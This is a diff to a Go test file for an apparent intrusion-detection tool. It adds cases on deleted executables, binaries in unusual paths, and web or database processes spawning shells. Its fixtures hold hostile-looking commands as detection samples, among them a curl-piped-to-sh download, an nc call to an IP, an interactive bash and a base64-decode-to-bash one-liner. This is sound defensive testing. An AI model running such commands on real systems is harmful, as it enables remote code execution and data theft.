@@ -57,6 +57,9 @@ func TestP1DeletedExecutable(t *testing.T) {
 		{"deleted by upgrade in usr", proc(10, 1, "sshd", "/usr/sbin/sshd (deleted)", "sshd"), Medium, "P1:/usr/sbin/sshd"},
 		{"replaced by an update", replaced(proc(10, 1, "sshd", "/usr/sbin/sshd (deleted)", "sshd")), Low, "P1:/usr/sbin/sshd"},
 		{"replaced outside the system folders", replaced(proc(10, 1, "x", "/tmp/.x (deleted)", "x")), High, "P1:/tmp/.x"},
+		{"deployed over in opt", replaced(proc(10, 1, "acmed", "/opt/acme/bin/acmed (deleted)", "acmed")), Medium, "P1:/opt/acme/bin/acmed"},
+		{"replaced in a hidden folder", replaced(proc(10, 1, "x", "/opt/.x/bin/x (deleted)", "x")), High, "P1:/opt/.x/bin/x"},
+		{"deleted in opt, nothing there", proc(10, 1, "acmed", "/opt/acme/bin/acmed (deleted)", "acmed"), High, "P1:/opt/acme/bin/acmed"},
 		{"deleted in lib", proc(10, 1, "x", "/lib/systemd/systemd-logind (deleted)", "x"), Medium, "P1:/lib/systemd/systemd-logind"},
 		{"library-like name is not /lib/", proc(10, 1, "x", "/library/x (deleted)", "x"), High, "P1:/library/x"},
 		{"memfd", proc(10, 1, "x", "/memfd:payload (deleted)", "x"), High, "P1:/memfd:payload"},
@@ -91,14 +94,33 @@ func TestP1DeletedExecutable(t *testing.T) {
 
 func TestP2DeveloperToolsAreLow(t *testing.T) {
 	for exe, want := range map[string]Severity{
-		"/home/u/.nvm/versions/node/v22/bin/node": Low,
-		"/root/.vscode-server/bin/1a2b/node":      Low,
-		"/home/u/.cargo/bin/tool":                 Low,
-		"/home/u/.nvm/versions/.x/miner":          High,
-		"/home/u/.cache/miner":                    High,
-		"/tmp/.vscode-server/node":                High,
-		"/opt/.nvm/versions/node":                 High,
-		"/home/u/.cargo/bin/../../../tmp/x":       High,
+		"/home/u/.nvm/versions/node/v22/bin/node":                    Low,
+		"/root/.vscode-server/bin/1a2b/node":                         Low,
+		"/home/u/.cargo/bin/tool":                                    Low,
+		"/home/u/.nvm/versions/.x/miner":                             High,
+		"/home/u/.cache/miner":                                       High,
+		"/tmp/.vscode-server/node":                                   High,
+		"/opt/.nvm/versions/node":                                    High,
+		"/home/u/.cargo/bin/../../../tmp/x":                          High,
+		"/app/.venv/bin/python3":                                     Low,
+		"/srv/portal/.venv/bin/python":                               Low,
+		"/tmp/.venv/bin/python":                                      High,
+		"/srv/.x/.venv/bin/python":                                   High,
+		"/home/u/.cache/puppeteer/chrome/linux-1/chrome":             Low,
+		"/home/u/.cache/ms-playwright/chromium-1/chrome":             Low,
+		"/home/u/.local/share/uv/python/cpython-3.12/bin/python3.12": Low,
+		"/home/u/.cache/puppeteer/.x/chrome":                         High,
+		"/tmp/.mount_ab12cd/usr/bin/app":                             Medium,
+		"/tmp/.mount_Obsidi6jT6ik/obsidian":                          Medium,
+		"/tmp/.mount_a-b12cdefgh/app":                                High,
+		"/tmp/.mount_abcdefghijklm/app":                              High,
+		"/tmp/.mount_ab12/usr/bin/app":                               High,
+		"/tmp/.mount_ab12cd/.x/app":                                  High,
+		"/tmp/go-build123456/b001/exe/main":                          Medium,
+		"/tmp/go-buildx/b001/exe/main":                               High,
+		"/tmp/go-build/main":                                         High,
+		"/home/u/.local/bin/tool":                                    Medium,
+		"/home/u/.local/bin/.x/tool":                                 High,
 	} {
 		got := runCheck(t, "P2", facts(proc(10, 1, "x", exe, "x")))
 		if len(got) != 1 || got[0].Severity != want {
@@ -117,7 +139,7 @@ func TestP2RunsFromUnusualLocation(t *testing.T) {
 		{"/var/tmp/payload", true},
 		{"/dev/shm/a.out", true},
 		{"/home/u/.cache/miner", true},
-		{"/home/u/.local/bin/tool", true},
+		{"/home/u/.local/share/x/tool", true},
 		{"/opt/.hidden/run", true},
 		{"/usr/bin/.real-bin", true},
 		{"/usr/sbin/sshd", false},
@@ -147,21 +169,30 @@ func TestP3SuspiciousParentChild(t *testing.T) {
 		parent, kid string
 		kidCmd      string
 		fire        bool
+		sev         Severity
 	}{
-		{"nginx spawns sh", "nginx", "sh", "sh -c sleep 3600", true},
-		{"apache spawns bash", "apache2", "bash", "bash -i", true},
-		{"php-fpm versioned spawns curl", "php-fpm8.3", "curl", "curl http://x/y", true},
-		{"postgres spawns python3", "postgres", "python3", "python3 -c x", true},
-		{"java spawns nc", "java", "nc", "nc 1.2.3.4 80", true},
-		{"node spawns perl", "node", "perl", "perl -e x", true},
-		{"httpd spawns wget", "httpd", "wget", "wget x", true},
-		{"mysqld spawns dash", "mysqld", "dash", "dash", true},
-		{"nginx spawns worker", "nginx", "nginx", "nginx: worker process", false},
-		{"nginx spawns non-tool", "nginx", "cat", "cat /etc/passwd", false},
-		{"sshd spawns bash", "sshd", "bash", "-bash", false},
-		{"systemd spawns sh", "systemd", "sh", "sh -c x", false},
-		{"bash spawns nginx", "bash", "nginx", "nginx", false},
-		{"php (not fpm) spawns sh", "php", "sh", "sh", false},
+		{"nginx spawns sh", "nginx", "sh", "sh -c sleep 3600", true, Medium},
+		{"apache spawns bash", "apache2", "bash", "bash -i", true, High},
+		{"php-fpm versioned spawns curl", "php-fpm8.3", "curl", "curl http://x/y", true, High},
+		{"postgres spawns python3", "postgres", "python3", "python3 -c x", true, High},
+		{"java spawns nc", "java", "nc", "nc 1.2.3.4 80", true, High},
+		{"node spawns perl", "node", "perl", "perl -e x", true, High},
+		{"httpd spawns wget", "httpd", "wget", "wget x", true, High},
+		{"mysqld spawns dash", "mysqld", "dash", "dash", true, High},
+		{"php-fpm sendmail", "php-fpm8.3", "sh", "sh -c /usr/sbin/sendmail -t -i", true, Medium},
+		{"java build", "java", "sh", "sh -c mvn package", true, Low},
+		{"node converter", "node", "bash", "bash -c convert a.png b.jpg", true, Low},
+		{"nginx download piped to shell", "nginx", "sh", "sh -c curl http://x/y|sh", true, High},
+		{"java writes to tmp", "java", "sh", "sh -c echo hi > /tmp/x", true, High},
+		{"tomcat decoder", "tomcat", "bash", "bash -c {echo,YQ==}|{base64,-d}|bash", true, High},
+		{"java python one-liner", "java", "sh", "sh -c python3 -c import_os", true, High},
+		{"java runs script with python", "java", "sh", "sh -c python3 report.py", true, Low},
+		{"nginx spawns worker", "nginx", "nginx", "nginx: worker process", false, ""},
+		{"nginx spawns non-tool", "nginx", "cat", "cat /etc/passwd", false, ""},
+		{"sshd spawns bash", "sshd", "bash", "-bash", false, ""},
+		{"systemd spawns sh", "systemd", "sh", "sh -c x", false, ""},
+		{"bash spawns nginx", "bash", "nginx", "nginx", false, ""},
+		{"php (not fpm) spawns sh", "php", "sh", "sh", false, ""},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			f := facts(
@@ -177,9 +208,9 @@ func TestP3SuspiciousParentChild(t *testing.T) {
 				return
 			}
 			g := got[0]
-			if g.Severity != High || g.Evidence["pid"] != "200" || g.Evidence["parent_pid"] != "100" ||
+			if g.Severity != tc.sev || g.Evidence["pid"] != "200" || g.Evidence["parent_pid"] != "100" ||
 				g.Evidence["parent_comm"] != tc.parent || g.Evidence["comm"] != tc.kid {
-				t.Errorf("finding = %+v", g)
+				t.Errorf("finding = %+v, want severity %v", g, tc.sev)
 			}
 			if strings.Contains(g.Key, "200") || strings.Contains(g.Key, "100") {
 				t.Errorf("key must not contain pids: %q", g.Key)
